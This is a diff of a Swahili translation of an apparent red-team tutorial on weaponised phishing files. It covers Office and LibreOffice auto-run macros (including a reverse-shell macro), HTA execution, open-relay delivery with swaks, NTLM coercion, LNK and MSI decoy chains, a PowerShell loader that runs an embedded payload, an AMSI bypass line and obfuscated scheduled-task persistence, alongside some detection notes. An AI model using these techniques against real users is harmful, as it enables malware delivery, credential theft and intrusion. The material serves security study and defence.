@@ -1,44 +1,44 @@
-# Faili na Hati za Phishing
+# <span class="translation-source-anchor" id="phishing-files--documents"></span>Faili na Hati za Hadaa
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Hati za Office
+## <span class="translation-source-anchor" id="office-documents"></span>Hati za Office
 
-Microsoft Word huthibitisha data ya faili kabla ya kufungua faili. Uthibitishaji wa data hufanywa kwa kutambua muundo wa data, kwa kuzingatia kiwango cha OfficeOpenXML. Ikiwa hitilafu yoyote itatokea wakati wa kutambua muundo wa data, faili inayochanganuliwa haitafunguliwa.
+Microsoft Word hukagua uhalali wa data ya faili kabla ya kuifungua. Uhakiki wa data hufanywa kwa kutambua muundo wa data kwa kuulinganisha na kiwango cha OfficeOpenXML. Ikiwa kosa lolote litatokea wakati wa utambuzi wa muundo wa data, faili inayochanganuliwa haitafunguliwa.
 
-Kwa kawaida, faili za Word zilizo na macros hutumia kiendelezi cha `.docm`. Hata hivyo, inawezekana kubadilisha jina la faili kwa kubadilisha kiendelezi chake na bado kuhifadhi uwezo wake wa kutekeleza macros.\
-Kwa mfano, faili ya RTF haiwezi kutumia macros kwa muundo wake, lakini faili ya DOCM iliyobadilishwa jina na kuitwa RTF itashughulikiwa na Microsoft Word na itaweza kutekeleza macros.\
-Vipengele na mbinu zilezile za ndani hutumika kwa programu zote za Microsoft Office Suite (Excel, PowerPoint, n.k.).
+Kwa kawaida, faili za Word zenye makro hutumia kiendelezi cha `.docm`. Hata hivyo, inawezekana kubadilisha jina la faili kwa kubadilisha kiendelezi chake na bado kuhifadhi uwezo wake wa kutekeleza makro.\
+Kwa mfano, faili ya RTF haiwezi kutumia makro kiasili, lakini faili ya DOCM ikibadilishwa jina kuwa RTF itashughulikiwa na Microsoft Word na itaweza kutekeleza makro.\
+Mifumo na taratibu zilezile za ndani zinatumika kwa programu zote za Microsoft Office Suite (Excel, PowerPoint n.k.).
 
-Unaweza kutumia amri ifuatayo kuangalia ni viendelezi vipi vitatekelezwa na baadhi ya programu za Office:
+Unaweza kutumia amri ifuatayo kuangalia ni viendelezi vipi vitakavyotekelezwa na baadhi ya programu za Office:
 
 ```bash
 assoc | findstr /i "word excel powerp"
 ```
 
-Faili za DOCX zinazorejelea template ya mbali (File –Options –Add-ins –Manage: Templates –Go) iliyo na macros pia zinaweza “kutekeleza” macros.
+Faili za DOCX zinazorejelea kiolezo cha mbali (Faili –Chaguo –Viongezi –Dhibiti: Violezo –Nenda) kilicho na makro zinaweza pia “kutekeleza” makro.
 
-### External Image Load
+### <span class="translation-source-anchor" id="external-image-load"></span>Upakiaji wa Picha za Nje
 
-Nenda kwa: _Insert --> Quick Parts --> Field_\
-_**Categories**: Links and References, **Filed names**: includePicture, and **Filename or URL**:_ http://<ip>/whatever
+Nenda kwenye: _Ingiza --> Vipengee vya Haraka --> Sehemu_\
+_**Vikundi**: Viungo na Marejeleo, **Majina ya sehemu**: includePicture, na **Jina la faili au URL**:_ http://<ip>/whatever
 
-![Office Documents - External Image Load: Nenda kwa: Insert -- Quick Parts -- Field](<../../images/image (155).png>)
+![Hati za Office - Upakiaji wa Picha za Nje: Nenda kwenye: Ingiza -- Vipengee vya Haraka -- Sehemu](<../../images/image (155).png>)
 
-Kwa maelekezo ya kuchanganua hati iliyopokelewa badala ya kuitengeneza, angalia [VBA macro analysis: junk code and UserForms](../basic-forensic-methodology/specific-software-file-type-tricks/office-file-analysis.md#vba-macro-analysis-junk-code-and-userforms).
+Kwa maelezo kuhusu kuchanganua hati iliyopokelewa badala ya kuunda moja, angalia [Uchambuzi wa makro ya VBA: msimbo taka na UserForms](../basic-forensic-methodology/specific-software-file-type-tricks/office-file-analysis.md#vba-macro-analysis-junk-code-and-userforms).
 
-### Macros Backdoor
+### <span class="translation-source-anchor" id="macros-backdoor"></span>Mlango wa Nyuma wa Makro
 
-Inawezekana kutumia macros kutekeleza code yoyote kutoka kwenye hati.
+Inawezekana kutumia makro kuendesha msimbo wowote kutoka kwenye hati.
 
-#### Autoload functions
+#### <span class="translation-source-anchor" id="autoload-functions"></span>Vitendaji vya kupakia kiotomatiki
 
-Kadiri zinavyotumika mara nyingi, ndivyo uwezekano wa AV kuzitambua unavyoongezeka.
+Kadiri vinavyotumiwa sana, ndivyo uwezekano wa AV kuvitambua unavyoongezeka.
 
 - AutoOpen()
 - Document_Open()
 
-#### Macros Code Examples
+#### <span class="translation-source-anchor" id="macros-code-examples"></span>Mifano ya Msimbo wa Makro
 
 ```vba
 Sub AutoOpen()
@@ -70,24 +70,24 @@ Set proc = GetObject("winmgmts:\\.\root\cimv2:Win32_Process")
 proc.Create "powershell <beacon line generated>
 ```
 
-#### Ondoa metadata mwenyewe
+#### <span class="translation-source-anchor" id="manually-remove-metadata"></span>Ondoa metadata wewe mwenyewe
 
-Nenda **File > Info > Inspect Document > Inspect Document**, ili kufungua Document Inspector. Bofya **Inspect**, kisha **Remove All** karibu na **Document Properties and Personal Information**.
+Nenda kwenye **Faili > Maelezo > Kagua Hati > Kagua Hati**, ambapo Kihakiki Hati kitaonekana. Bofya **Kagua** kisha **Ondoa Zote** kando ya **Sifa za Hati na Taarifa za Kibinafsi**.
 
-#### Kiendelezi cha Doc
+#### <span class="translation-source-anchor" id="doc-extension"></span>Kiendelezi cha DOC
 
-Ukimaliza, chagua menyu kunjuzi ya **Save as type**, badilisha umbizo kutoka **`.docx`** hadi Word 97-2003 **`.doc`**.\
-Fanya hivi kwa sababu **huwezi kuhifadhi macro ndani ya `.docx`** na kuna **unyanyapaa** **unaohusishwa na** kiendelezi cha macro-enabled **`.docm`** (kwa mfano, ikoni ya thumbnail ina `!` kubwa na baadhi ya gateway za wavuti/barua pepe huzizuia kabisa). Kwa hiyo, kiendelezi hiki cha zamani cha **`.doc` ndicho chaguo bora la kati**.
+Ukimaliza, chagua menyu kunjuzi ya **Hifadhi kama aina** , badilisha umbizo kutoka **`.docx`** hadi **Word 97-2003 `.doc`**.\
+Fanya hivi kwa sababu **huwezi kuhifadhi makro ndani ya `.docx`** na kuna **unyanyapaa** **kuhusu** kiendelezi cha makro kinachowezeshwa **`.docm`** (kwa mfano, ikoni ya kijipicha ina alama kubwa ya `!` na baadhi ya lango za wavuti/barua pepe huzizuia kabisa). Kwa hivyo, kiendelezi hiki cha **zamani cha `.doc` ndicho suluhisho bora la kati**.
 
-#### Jenereta za Malicious Macros
+#### <span class="translation-source-anchor" id="malicious-macros-generators"></span>Vijenereta vya makro hasidi
 
-- MacOS
+- macOS
   - [**macphish**](https://github.com/cldrn/macphish)
-  - [**Mythic Macro Generator**](https://github.com/cedowens/Mythic-Macro-Generator)
+  - [**Kijenereta cha Makro cha Mythic**](https://github.com/cedowens/Mythic-Macro-Generator)
 
-## Macros za LibreOffice ODT zinazojiendesha kiotomatiki (Basic)
+## <span class="translation-source-anchor" id="libreoffice-odt-auto-run-macros-basic"></span>Makro za LibreOffice ODT zinazojiendesha (Basic)
 
-Nyaraka za LibreOffice Writer zinaweza kupachika macros za Basic na kuzifanya zitekelezwe kiotomatiki faili linapofunguliwa kwa kuhusisha macro na tukio la **Open Document** (Tools → Customize → Events → Open Document → Macro…).<sup>[[1]](#references)</sup> Macro rahisi ya reverse shell inaonekana hivi:
+Hati za LibreOffice Writer zinaweza kupachika makro za Basic na kuzitekeleza kiotomatiki faili inapofunguliwa kwa kuhusisha makro na tukio la **Open Document** (Tools → Customize → Events → Open Document → Macro…).<sup>[[1]](#references)</sup> Makro rahisi ya reverse shell inaonekana hivi:
 
 ```vb
 Sub Shell
@@ -95,18 +95,18 @@ Sub Shell
 End Sub
 ```
 
-Kumbuka alama za nukuu zilizorudiwa mara mbili (`""`) ndani ya string – LibreOffice Basic huzitumia kuwakilisha alama halisi za nukuu, kwa hivyo payload zinazoishia kwa `...==""")` hudumisha uwiano sahihi wa amri ya ndani na hoja ya Shell.
+Kumbuka alama za nukuu zilizorudiwa (`""`) ndani ya mfuatano wa herufi – LibreOffice Basic huzitumia kuwakilisha alama halisi za nukuu, kwa hivyo mizigo inayomalizia kwa `...==""")` huweka amri ya ndani na hoja ya Shell zikiwa na mabano yanayolingana.
 
 Vidokezo vya uwasilishaji:
 
-- Hifadhi kama `.odt` na uhusishe macro na tukio la hati ili iendeshe mara tu hati inapofunguliwa.
-- Unapotuma barua pepe kwa `swaks`, tumia `--attach @resume.odt` (`@` inahitajika ili baiti za faili, badala ya maandishi ya jina la faili, zitumwe kama kiambatisho). Hili ni muhimu unapodhulumu seva za SMTP zinazokubali wapokeaji holela wa `RCPT TO` bila uthibitishaji.
+- Hifadhi kama `.odt` na uhusishe makro na tukio la hati ili litekelezwe mara tu hati inapofunguliwa.
+- Unapotuma barua pepe kwa kutumia `swaks`, tumia `--attach @resume.odt` (inahitajika `@` ili baiti za faili, badala ya mfuatano wa jina la faili, zitumwe kama kiambatisho). Hili ni muhimu sana unapotumia vibaya seva za SMTP zinazokubali wapokeaji wowote wa `RCPT TO` bila uthibitishaji.
 
-## Faili za HTA
+## <span class="translation-source-anchor" id="hta-files"></span>Faili za HTA
 
-HTA ni programu ya Windows **inayochanganya HTML na lugha za scripting (kama VBScript na JScript)**. Hutengeneza kiolesura cha mtumiaji na huendeshwa kama programu "inayoaminika kikamilifu", bila vikwazo vya modeli ya usalama ya kivinjari.
+HTA ni programu ya Windows ambayo **huunganisha HTML na lugha za uandishi (kama vile VBScript na JScript)**. Hutengeneza kiolesura cha mtumiaji na kutekelezwa kama programu "inayoaminika kikamilifu", bila vikwazo vya modeli ya usalama ya kivinjari.
 
-HTA huendeshwa kwa kutumia **`mshta.exe`**, ambayo kwa kawaida **husakinishwa** pamoja na **Internet Explorer**, hivyo `mshta` hutegemea IE. Kwa hiyo, ikiwa IE imeondolewa, HTA hazitaweza kuendeshwa.
+HTA hutekelezwa kwa kutumia **`mshta.exe`**, ambayo kwa kawaida **husakinishwa** pamoja na **Internet Explorer**, hivyo **`mshta` hutegemea IE**. Kwa hivyo, ikiwa imeondolewa, HTA hazitaweza kutekelezwa.
 
 ```html
 <--! Basic HTA Execution -->
@@ -163,17 +163,17 @@ HTA huendeshwa kwa kutumia **`mshta.exe`**, ambayo kwa kawaida **husakinishwa** 
 </script>
 ```
 
-## Kadi za viambatisho bandia katika barua pepe ya HTML
+## <span class="translation-source-anchor" id="fake-attachment-cards-in-html-email"></span>Kadi bandia za viambatisho kwenye barua pepe za HTML
 
-Barua pepe ya HTML inaweza kuiga kadi asilia ya mtoa huduma ya kuonyesha kiambatisho badala ya kuwa na kiambatisho halisi. Talos iliona kadi ya Gmail iliyoundwa upya kutoka sehemu nne za MIME za PNG za ndani zilizosimbwa kwa Base64. Udhibiti kamili wa mwonekano uliwekwa ndani ya anchor moja, na thamani ya mpokeaji katika `?m=<target-id>` iliwezesha ufuatiliaji kwa kila mpokeaji. Kiungo kilianza na `//` badala ya `http://` au `https://`; vivinjari hutatua umbizo hilo la protocol-relative, lakini zana za kutoa URL zinazolingana tu na URL kamili zinaweza kukikosa.<sup>[[11]](#references)</sup>
+Barua pepe ya HTML inaweza kuiga kadi ya asili ya mtoa huduma ya kuhakiki kiambatisho badala ya kuwa na kiambatisho halisi. Talos iliona kadi ya Gmail iliyoundwa upya kutoka sehemu nne za MIME za PNG zilizopachikwa na kusimbwa kwa Base64. Kiolesura kizima cha kuona kilifungwa ndani ya kiungo kimoja, na thamani ya mpokeaji katika `?m=<target-id>` iliwezesha ufuatiliaji kwa kila mpokeaji. Kiungo kilianza kwa `//` badala ya `http://` au `https://`; vivinjari hutatua umbo hilo linalohusiana na itifaki, lakini vichimbaji vya URL vinavyotambua URL zilizoainishwa kikamilifu pekee vinaweza kukikosa.<sup>[[11]](#references)</sup>
 
-Wakati wa uchanganuzi, kagua MIME ghafi badala ya kuamini orodha ya viambatisho inavyoonyeshwa. Tambua jinsi sehemu za picha za ndani zinavyounda kadi inayoonekana, bainisha anchor inayoizunguka, na urekebishe thamani za `href` za protocol-relative kabla ya kutoa URL.<sup>[[11]](#references)</sup>
+Wakati wa uchanganuzi, kagua MIME ghafi badala ya kuamini orodha ya viambatisho inavyoonyeshwa. Jenga upya jinsi sehemu za picha zilizopachikwa zinavyounda kadi inayoonekana, tambua kiungo kilichoifunga, na urekebishe thamani za `href` zinazohusiana na itifaki kabla ya kutoa URL.<sup>[[11]](#references)</sup>
 
-Kwa majaribio ya kughushi mtumaji wa envelope/header na ulinganifu wa DMARC, angalia [Hatua za kukabiliana na kughushi barua pepe za SMTP](../../network-services-pentesting/pentesting-smtp/index.html#spf-pass-with-an-unaligned-visible-sender).
+Kwa majaribio ya kughushi mtumaji wa bahasha/kichwa na ya ulinganifu wa DMARC, angalia [Hatua za kukabiliana na kughushi barua pepe za SMTP](../../network-services-pentesting/pentesting-smtp/index.html#spf-pass-with-an-unaligned-visible-sender).
 
-## Kulazimisha Uthibitishaji wa NTLM
+## <span class="translation-source-anchor" id="forcing-ntlm-authentication"></span>Kulazimisha Uthibitishaji wa NTLM
 
-Kuna njia kadhaa za **kulazimisha uthibitishaji wa NTLM "kwa mbali"**. Kwa mfano, unaweza kuongeza **picha zisizoonekana** kwenye barua pepe au HTML ambayo mtumiaji atafungua (hata HTTP MitM?). Au mtumie mwathiriwa **anwani ya faili** itakayochochea **uthibitishaji** kwa **kufungua tu folda.**
+Kuna njia kadhaa za **kulazimisha uthibitishaji wa NTLM “ukiwa mbali”**; kwa mfano, unaweza kuongeza **picha zisizoonekana** kwenye barua pepe au HTML ambayo mtumiaji atafikia (hata MitM ya HTTP?). Au mtumie mwathiriwa **anwani ya faili** zitakazoweza **kuanzisha** **uthibitishaji** kwa **kufungua folda tu.**
 
 **Angalia mawazo haya na mengine kwenye kurasa zifuatazo:**
 
@@ -187,38 +187,38 @@ Kuna njia kadhaa za **kulazimisha uthibitishaji wa NTLM "kwa mbali"**. Kwa mfano
 ../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md
 {{#endref}}
 
-### NTLM Relay
+### <span class="translation-source-anchor" id="ntlm-relay"></span>Uelekezaji upya wa NTLM
 
-Usisahau kwamba unaweza si tu kuiba hash au uthibitishaji, bali pia **kufanya mashambulizi ya NTLM relay**:
+Usisahau kwamba unaweza si tu kuiba heshi au uthibitishaji, bali pia **kufanya mashambulizi ya uelekezaji upya wa NTLM**:
 
-- [**Mashambulizi ya NTLM Relay**](../pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#ntml-relay-attack)
-- [**AD CS ESC8 (NTLM relay hadi vyeti)**](../../windows-hardening/active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints-esc8)
+- [**Mashambulizi ya uelekezaji upya wa NTLM**](../pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#ntml-relay-attack)
+- [**AD CS ESC8 (uelekezaji upya wa NTLM kwenye vyeti)**](../../windows-hardening/active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints-esc8)
 
-## LNK ya kuweka amri za ndani kupitia `ftp.exe`
+## <span class="translation-source-anchor" id="lnk-to-ftpexe-local-command-staging"></span>Njia ya mkato ya LNK kwenda `ftp.exe` kwa ajili ya kupanga amri za ndani
 
-Njia ya mkato inaweza kuwasha `ftp.exe -s:icon.ico` ikiwa na faili ya amri za maandishi iliyofichwa kwa kutumia kiendelezi cha picha.<sup>[[12]](#references)</sup> Chaguo la `-s:` husoma amri za FTP za ndani; kwenye Windows 8 na matoleo mapya zaidi, faili hiyo lazima iwe imesimbwa kwa UTF-8.<sup>[[13]](#references)</sup> Mstari unaoanza na `!` huendesha amri ya ndani kupitia `cmd /c`, bila kuituma amri hiyo kwa seva ya FTP. Muunganisho wa FTP hauhitajiki kwa njia hii ya utekelezaji wa ndani.<sup>[[14]](#references)</sup> Katika mnyororo ulioripotiwa, hati ya FTP ilifikia faili ya pili ya amri. Mstari mzima wa `!` ni muhimu: `!more res.ico` pekee huonyesha faili, ilhali bomba linaloelekezwa kwa `cmd` hutekeleza yaliyomo.<sup>[[12]](#references)[[14]](#references)</sup>
+Njia ya mkato inaweza kuanzisha `ftp.exe -s:icon.ico` ikiwa na faili ya amri za maandishi iliyofichwa kwa kiendelezi cha picha.<sup>[[12]](#references)</sup> Chaguo la `-s:` husoma amri za FTP za ndani; kwenye Windows 8 na matoleo ya baadaye, faili hiyo lazima iwe na usimbaji wa UTF-8.<sup>[[13]](#references)</sup> Mstari unaoanza na `!` huendesha amri ya ndani kupitia `cmd /c`, bila kutuma amri hiyo kwa seva ya FTP. Muunganisho wa FTP hauhitajiki kwa njia hii ya utekelezaji wa ndani.<sup>[[14]](#references)</sup> Katika mlolongo ulioripotiwa, hati ya FTP ilifikia faili ya pili ya amri. Mstari mzima wa `!` ndio muhimu: `!more res.ico` pekee huonyesha faili, ilhali kuelekeza matokeo kupitia `cmd` hutekeleza yaliyomo.<sup>[[12]](#references)[[14]](#references)</sup>
 
-Mnyororo huohuo ulitumia kazi inayojirudia kusoma upya faili ya amri inayoweza kuandikwa badala ya kusakinisha executable mpya kwa kila sasisho. Kitendo cha kazi kilikuwa `conhost --headless cmd /c more C:\Users\Public\Music\err.log|cmd`; faili hiyo ilikuwa na amri iliyopakua maelekezo ilipoendeshwa. Toleo linalohusiana lilipakua faili mbadala ya amri kabla ya utekelezaji uliopangwa. Faili lazima iwepo na isomeke kazi inapotekelezwa; `conhost` haiinui ruhusa za kazi zaidi ya tokeni ya mtumiaji iliyosanidiwa.<sup>[[12]](#references)</sup> Angalia [utekelezaji wa kazi zilizopangwa](../../windows-hardening/lateral-movement/atexec.md) kwa maelezo ya utendaji wa kazi.
+Mlolongo huohuo ulitumia kazi inayojirudia ili kusoma upya faili ya amri inayoweza kuandikwa, badala ya kusakinisha programu mpya inayotekelezeka kwa kila sasisho. Kitendo cha kazi kilikuwa `conhost --headless cmd /c more C:\Users\Public\Music\err.log|cmd`; faili hiyo ilikuwa na amri iliyochukua maagizo ilipoendeshwa. Toleo lingine linalohusiana lilipakua faili mbadala ya amri kabla ya muda ulioratibiwa wa kuendesha. Faili lazima iwepo na iweze kusomwa kazi inapoanza; `conhost` haiinui ruhusa za kazi zaidi ya tokeni ya mtumiaji iliyosanidiwa.<sup>[[12]](#references)</sup> Tazama [utekelezaji wa kazi zilizoratibiwa](../../windows-hardening/lateral-movement/atexec.md) kwa maelezo ya jinsi kazi zinavyofanya kazi.
 
-## Njia ya mkato ya VHDX yenye MSI iliyofichwa na hati ya chambo
+## <span class="translation-source-anchor" id="vhdx-shortcut-with-hidden-msi-and-decoy-document"></span>Njia ya mkato ya VHDX yenye MSI iliyofichwa na hati ya chambo
 
-VHDX iliyowekwa inaweza kuonyesha LNK inayoonekana huku ikiwa na MSI na lahajedwali la chambo lililofichwa kwenye volume hiyo hiyo. Katika mnyororo ulioripotiwa, LNK ilitumia `cmd.exe /c Visa_Details.msi & Attachment-2.xls`. Kitenganishi cha `&` hufungua hati ya chambo hata kama amri ya kisakinishi itashindwa; kufunguka kwa hati hakuthibitishi kuwa usakinishaji umefaulu. Hii ni tofauti ya uwasilishaji ya [utekelezaji wa custom action ya MSI](../../windows-hardening/windows-local-privilege-escalation/create-msi-with-wix.md), si kupandisha ruhusa kwa MSI yenyewe.<sup>[[12]](#references)</sup>
+VHDX iliyowekwa inaweza kuonyesha LNK inayoonekana huku ikificha MSI na lahajedwali la chambo katika hifadhi hiyo hiyo. Katika mlolongo ulioripotiwa, LNK ilitumia `cmd.exe /c Visa_Details.msi & Attachment-2.xls`. Kitenganishi cha `&` hufungua hati ya chambo hata kama amri ya kisakinishi itashindwa; kufunguka kwa hati si uthibitisho kwamba usakinishaji umefaulu. Huu ni utofauti wa uwasilishaji wa [utekelezaji wa kitendo maalum cha MSI](../../windows-hardening/windows-local-privilege-escalation/create-msi-with-wix.md), wala si ongezeko la ruhusa za MSI lenyewe.<sup>[[12]](#references)</sup>
 
-Kwa MSI hii, `CustomAction.Type` **194** huunganisha EXE iliyohifadhiwa kwenye jedwali la `Binary` (**2**) na bendera za kupuuza msimbo wa kurudi (**64**) na za uendeshaji usio sawia (**128**). Mchanganyiko wa **64 + 128** unamaanisha Windows Installer haisubiri EXE ikamilike; bendera ya 128 pekee ingesubiri hadi mwisho wa mfuatano.<sup>[[15]](#references)[[16]](#references)</sup> Linganisha `Source` ya kitendo na jedwali la `Binary` pamoja na mahali pake kwenye `InstallExecuteSequence` kabla ya kuhusisha utekelezaji na EXE hiyo iliyopachikwa.<sup>[[12]](#references)[[15]](#references)</sup> [Njia ya UNC ya WebDAV inaweza kuwasilisha MSI ya mbali](../../network-services-pentesting/pentesting-web/put-method-webdav.md#remote-msi-from-a-webdav-unc-path), lakini hiyo ni njia tofauti ya kuingia.
+Kwa MSI hii, `CustomAction.Type` **194** huunganisha EXE iliyohifadhiwa kwenye jedwali la `Binary` (**2**) na alama za kupuuza msimbo wa kurudi (**64**) na utekelezaji wa wakati mmoja (**128**). Mchanganyiko wa **64 + 128** unamaanisha Windows Installer haisubiri EXE imalize; alama ya 128 pekee ingesubiri hadi mwisho wa mfuatano.<sup>[[15]](#references)[[16]](#references)</sup> Kagua `Source` ya kitendo ukilinganisha na jedwali la `Binary` na mahali pake katika `InstallExecuteSequence` kabla ya kuhusisha utekelezaji na EXE hiyo iliyopachikwa.<sup>[[12]](#references)[[15]](#references)</sup> [Njia ya UNC ya WebDAV inaweza kuwasilisha MSI ya mbali](../../network-services-pentesting/pentesting-web/put-method-webdav.md#remote-msi-from-a-webdav-unc-path), lakini hiyo ni njia tofauti ya kuanzisha.
 
-## LNK Loaders + Payloads zilizopachikwa kwenye ZIP (mnyororo usiotumia faili)
+## <span class="translation-source-anchor" id="lnk-loaders--zip-embedded-payloads-fileless-chain"></span>Vipakiaji vya LNK + Mizigo inayopachikwa ndani ya ZIP (msururu usio na faili)
 
-Kampeni zenye ufanisi mkubwa huwasilisha ZIP yenye hati mbili halali za chambo (PDF/DOCX) na LNK hasidi. Ujanja ni kwamba PowerShell loader halisi imehifadhiwa ndani ya baiti ghafi za ZIP baada ya alama ya kipekee, na LNK huitoa na kuiendesha kikamilifu kwenye kumbukumbu.<sup>[[2]](#references)</sup>
+Kampeni zenye ufanisi mkubwa hutuma faili ya ZIP iliyo na nyaraka mbili halali za chambo (PDF/DOCX) na faili hasidi ya .lnk. Mbinu ni kwamba kipakiaji halisi cha PowerShell huhifadhiwa ndani ya baiti ghafi za ZIP baada ya alama ya kipekee, na .lnk huitoa na kuiendesha yote kwenye kumbukumbu.<sup>[[2]](#references)</sup>
 
-Mtiririko wa kawaida unaotekelezwa na amri ya mstari mmoja ya PowerShell ndani ya LNK:
+Mtiririko wa kawaida unaotekelezwa na amri fupi ya mstari mmoja ya PowerShell kwenye .lnk:
 
-1) Tafuta ZIP asilia kwenye njia za kawaida: Desktop, Downloads, Documents, %TEMP%, %ProgramData%, na folda mama ya saraka ya sasa ya kufanya kazi.
-2) Soma baiti za ZIP na utafute alama iliyowekwa mapema (kwa mfano, xFIQCV). Kila kitu baada ya alama hiyo ni PowerShell payload iliyopachikwa.
-3) Nakili ZIP hadi %ProgramData%, itoe hapo, kisha ufungue .docx ya chambo ili ionekane halali.
-4) Epuka AMSI kwa mchakato wa sasa: [System.Management.Automation.AmsiUtils]::amsiInitFailed = $true
-5) Ondoa obfuscation ya hatua inayofuata (kwa mfano, ondoa herufi zote za #) na uitekeleze kwenye kumbukumbu.
+1) Tafuta ZIP ya awali katika njia za kawaida: Eneo-kazi, Vipakuliwa, Hati, %TEMP%, %ProgramData%, na folda mama ya saraka ya sasa ya kufanya kazi.
+2) Soma baiti za ZIP na utafute alama iliyowekwa moja kwa moja kwenye msimbo (kwa mfano, xFIQCV). Kila kitu baada ya alama hiyo ndicho kishikizo cha PowerShell kilichopachikwa.
+3) Nakili ZIP hadi %ProgramData%, itoe hapo, kisha ufungue faili ya chambo ya .docx ili ionekane halali.
+4) Bypassi AMSI kwa mchakato wa sasa: `[System.Management.Automation.AmsiUtils]::amsiInitFailed = $true`
+5) Ondoa ufichaji wa hatua inayofuata (kwa mfano, ondoa herufi zote za #) na uitekeleze kwenye kumbukumbu.
 
-Mfano wa muundo msingi wa PowerShell wa kutoa na kuendesha hatua iliyopachikwa:
+Mfano wa muundo wa msingi wa PowerShell wa kutoa na kuendesha hatua iliyopachikwa:
 
 ```powershell
 $marker   = [Text.Encoding]::ASCII.GetBytes('xFIQCV')
@@ -238,34 +238,34 @@ Invoke-Expression $code
 ```
 
 Vidokezo
-- Uwasilishaji mara nyingi hutumia vibaya subdomain za PaaS zinazoaminika (kwa mfano, *.herokuapp.com) na huenda ukaweka masharti ya kuwasilisha payloads (kwa mfano, kutuma ZIP zisizo na madhara kulingana na IP/UA).
-- Hatua inayofuata mara nyingi hufungua usimbaji wa shellcode ya base64/XOR na kuitekeleza kupitia Reflection.Emit + VirtualAlloc ili kupunguza mabaki kwenye diski.
+- Mara nyingi usambazaji hutumia vibaya vikoa vidogo vya PaaS vinavyoaminika (kwa mfano, *.herokuapp.com), na huenda vikadhibiti ufikishaji wa mizigo (kwa mfano, kutoa ZIP zisizo na madhara kulingana na IP/UA).
+- Hatua inayofuata mara nyingi hufungua usimbaji wa shellcode ya base64/XOR na kuiendesha kupitia Reflection.Emit + VirtualAlloc ili kupunguza mabaki kwenye diski.
 
-Uendelevu uliotumika katika mlolongo huohuo
-- Utekaji wa COM TypeLib wa kidhibiti cha Microsoft Web Browser ili IE/Explorer au programu yoyote inayokipachika ikizinduliwa upya, izindue payload kiotomatiki.<sup>[[2]](#references)[[4]](#references)</sup> Tazama maelezo na amri zilizo tayari kutumika hapa:
+Uendelevu uliotumika katika msururu huo huo
+- Utekaji wa COM TypeLib wa kidhibiti cha Microsoft Web Browser ili IE/Explorer au programu yoyote inayokipachika ianzishe upya mzigo kiotomatiki.<sup>[[2]](#references)[[4]](#references)</sup> Tazama maelezo na amri zilizo tayari kutumika hapa:
 
 {{#ref}}
 ../../windows-hardening/windows-local-privilege-escalation/com-hijacking.md
 {{#endref}}
 
-Uwindaji/IOCs
-- Faili za ZIP zilizo na mfuatano wa alama za ASCII (kwa mfano, xFIQCV) ulioongezwa mwishoni mwa data ya archive.
-- Faili za .lnk zinazochunguza folda za mzazi/mtumiaji ili kupata ZIP na kufungua hati ya chambo.
-- Uharibifu wa AMSI kupitia [System.Management.Automation.AmsiUtils]::amsiInitFailed.
-- Minyororo mirefu ya barua za kikazi inayoishia na viungo vilivyohifadhiwa kwenye vikoa vya PaaS vinavyoaminika.
+Hunting/IOCs
+- Faili za ZIP zilizo na mfuatano wa alama wa ASCII (kwa mfano, xFIQCV) ulioongezwa mwishoni mwa data ya kumbukumbu.
+- .lnk inayochunguza folda za mzazi/za mtumiaji ili kupata ZIP na kufungua hati ya chambo.
+- Kuchezea AMSI kupitia `[System.Management.Automation.AmsiUtils]::amsiInitFailed`.
+- Mazungumzo marefu ya kibiashara yanayohitimishwa kwa viungo vilivyopangishwa chini ya vikoa vya PaaS vinavyoaminika.
 
-## Uwekaji wa chambo kwanza kupitia LNK → uendelevu kupitia scheduled task → kupakia CPL kutoka pembeni kwa kutumia programu inayoaminika
+## <span class="translation-source-anchor" id="lnk-decoy-first-staging--scheduled-task-persistence--trusted-cpl-side-loading"></span>Uwekaji wa hatua kwa kutumia LNK inayoanza na chambo → uendelevu kupitia kazi iliyoratibiwa → upakiaji wa pembeni wa CPL inayoaminika
 
-Muundo mwingine unaojirudia ni **`.lnk` inayojifanya hati** ambayo hufungua mara moja chambo kisicho na madhara huku ikiweka mlolongo halisi chinichini.<sup>[[3]](#references)</sup>
+Mchoro mwingine unaojirudia ni **.lnk `.lnk`inayojifanya kuwa hati** inayofungua mara moja chambo kisicho na madhara huku ikiweka msururu halisi chinichini.<sup>[[3]](#references)</sup>
 
-Mtiririko ulioonekana:
-1. Njia ya mkato **hujifanya kuwa PDF** na hutumia `conhost.exe` au programu mbadala inayofanana kuzindua downloader ya PowerShell iliyofichwa.
-2. PowerShell hugawanya tokeni zilizo wazi (`iw''r`, `g''c''i`, `r''e''n`, `c''p''i`, `&(g''cm sch*)`) ili mifumo rahisi ya ugunduzi inayotafuta `iwr`, `gci`, `ren`, `cpi` au `schtasks` isiione amri hiyo.
-3. Stager hupakua **hati ya chambo kwanza**, huifungua ili mwathiriwa aione, kisha huunda upya faili hasidi chinichini.
-4. Payloads zinaweza kuandikwa kwa **viendelezi vya faili vya chambo** kisha kubadilishwa majina kwa kuondoa herufi za ziada, na hivyo kuchelewesha kuonekana kwa faili za `.exe` / `.cpl` zilizo wazi.
-5. Uendelevu huwekwa kupitia **scheduled task inayotekelezwa kila dakika**, ambayo huzindua binary ya host inayoaminika kutoka kwenye njia inayoweza kuandikiwa na mtumiaji.
+Mtiririko wa kazi ulioonekana:
+1. Njia ya mkato **hujifanya kuwa PDF** na hutumia `conhost.exe` au proksi inayofanana kuzindua kipakuaji cha PowerShell kilichofichwa.
+2. PowerShell hugawanya tokeni zilizo wazi (`iw''r`, `g''c''i`, `r''e''n`, `c''p''i`, `&(g''cm sch*)`) ili ugunduzi rahisi unaotafuta `iwr`, `gci`, `ren`, `cpi`, au `schtasks` usilione agizo hilo.
+3. Kipangaji hupakua **hati ya chambo kwanza**, huifungua kwa mwathiriwa, kisha huunda upya faili hasidi chinichini.
+4. Mizigo vinaweza kuandikwa kwa **viendelezi bandia** na kisha kubadilishwa majina kwa kuondoa herufi za kujaza, hivyo kuchelewesha kuonekana kwa faili dhahiri za `.exe` / `.cpl`.
